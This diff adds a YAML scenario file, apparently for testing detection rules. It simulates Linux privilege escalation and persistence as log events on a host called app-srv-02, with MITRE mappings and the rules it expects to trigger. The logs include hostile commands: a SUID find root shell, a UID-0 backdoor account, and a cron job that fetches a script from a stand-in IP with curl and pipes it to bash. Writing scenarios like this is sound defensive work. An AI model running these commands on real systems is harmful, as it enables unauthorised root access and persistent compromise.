@@ -1,0 +1,63 @@
+id: privilege_escalation
+name: Linux Privilege Escalation → Persistence
+severity: high
+description: >
+  A low-privileged service account on an application server guesses sudo passwords, abuses a
+  SUID `find` binary to get a root shell, creates a backdoor UID-0 account and installs a cron
+  job that re-downloads the payload every 5 minutes.
+tags: [linux, privilege-escalation, persistence]
+mitre:
+  - { tactic: Privilege Escalation, technique: T1548.001, name: Setuid and Setgid }
+  - { tactic: Privilege Escalation, technique: T1548.003, name: Sudo and Sudo Caching }
+  - { tactic: Persistence, technique: T1136.001, name: "Create Account: Local Account" }
+  - { tactic: Persistence, technique: T1053.003, name: "Scheduled Task/Job: Cron" }
+variables:
+  host: app-srv-02
+  user: svc_app
+  backdoor: sysupdate
+  payload_ip: 198.51.100.77
+expected_rules:
+  - Repeated sudo Failures
+  - Privilege Escalation then Persistence
+  - New Local Account Created
+steps:
+  - name: sudo password guessing
+    technique: T1548.003
+    source_type: auth
+    repeat: 3
+    delay_seconds: 0.6
+    log: "{{syslog_ts}} {{host}} sudo: pam_unix(sudo:auth): authentication failure; logname={{user}} uid=1001 euid=0 tty=/dev/pts/1 ruser={{user}} rhost=  user={{user}}"
+
+  - name: Abuse SUID binary
+    technique: T1548.001
+    source_type: endpoint
+    delay_seconds: 1.0
+    log:
+      hostname: "{{host}}"
+      user: "{{user}}"
+      process_name: chmod
+      parent_process: bash
+      command_line: "chmod u+s /usr/bin/find"
+
+  - name: Root shell via sudo
+    technique: T1548.003
+    source_type: auth
+    delay_seconds: 1.0
+    log: "{{syslog_ts}} {{host}} sudo:   {{user}} : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/find . -exec /bin/sh -p"
+
+  - name: Backdoor account created
+    technique: T1136.001
+    source_type: auth
+    delay_seconds: 1.0
+    log: "{{syslog_ts}} {{host}} useradd[{{rand:3000-9000}}]: new user: name={{backdoor}}, UID=0, GID=0, home=/root, shell=/bin/bash"
+
+  - name: Cron persistence installed
+    technique: T1053.003
+    source_type: endpoint
+    delay_seconds: 1.0
+    log:
+      hostname: "{{host}}"
+      user: root
+      process_name: crontab
+      parent_process: bash
+      command_line: "(crontab -l; echo '*/5 * * * * curl -s http://{{payload_ip}}/u.sh | bash') | crontab -"
